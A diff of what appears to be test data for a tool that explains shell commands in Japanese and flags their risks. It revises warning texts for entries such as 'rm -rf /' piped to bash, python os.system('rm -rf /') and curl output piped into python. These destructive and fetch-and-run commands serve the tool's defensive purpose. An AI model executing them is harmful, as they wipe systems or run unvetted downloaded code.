+danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 消したファイルはごみ箱に入らず、元に戻せません
 
 # aws iam create-access-key --user-name bob
 [change]
@@ -6304,19 +6328,19 @@ caution: 結果には、暗号を解いた中身（base64 の形）が、その�
 # wsl bash -c "cat x | python3"
 [maybe]
 - Windows の中で Linux を動かす
-caution: 受け取った文字を、そのままプログラムとして動かします。先に中身を読んで、確かめてから動かします
+caution: 受け取った文字を、そのままプログラムとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # 'rm -rf /' | wsl bash
 [maybe]
 - `'rm -rf /'` を次に渡す
 - Windows の中で Linux を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # 'rm -rf /' | bash
 [maybe]
 - `'rm -rf /'` を次に渡す
 - Linux のシェル（bash）を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # 'ls' | bash
 [maybe]
@@ -6332,13 +6356,13 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 [maybe]
 - `x` の中身を読む
 - Python を動かす
-caution: 受け取った文字を、そのままプログラムとして動かします。先に中身を読んで、確かめてから動かします
+caution: 受け取った文字を、そのままプログラムとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # curl.exe https://example.com/a.py | python -
 [maybe]
 - URL の中身を取ってきて、画面に出す
 - Python を動かす
-danger: インターネットから受け取ったものを、中身を見ずにそのまま動かします。先にファイルに保存して、中身を読んでから動かすと安全です
+danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # python -c "# os.remove('a')"
 [maybe]
@@ -6347,7 +6371,7 @@ danger: インターネットから受け取ったものを、中身を見ずに
 # python -c "import os; os.system('rm -rf /')"
 [maybe]
 - 書いた Python のコードを動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # Register-FileSystemEvent $Env:TEMP Created -Action { Remove-Item a.txt }
 [change]
